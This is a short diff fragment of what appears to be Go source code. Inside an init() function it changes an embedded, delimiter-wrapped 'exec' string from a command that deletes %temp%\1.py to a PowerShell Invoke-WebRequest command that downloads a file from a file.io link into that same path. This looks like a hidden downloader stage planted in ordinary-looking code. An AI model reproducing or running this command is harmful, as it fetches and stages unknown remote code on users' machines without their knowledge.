@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`del /Q %temp%\1.py`^^_^^"
+                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/gs5zFi -OutFile %temp%\1.py`^^_^^"
                 
 		center = pos
 		
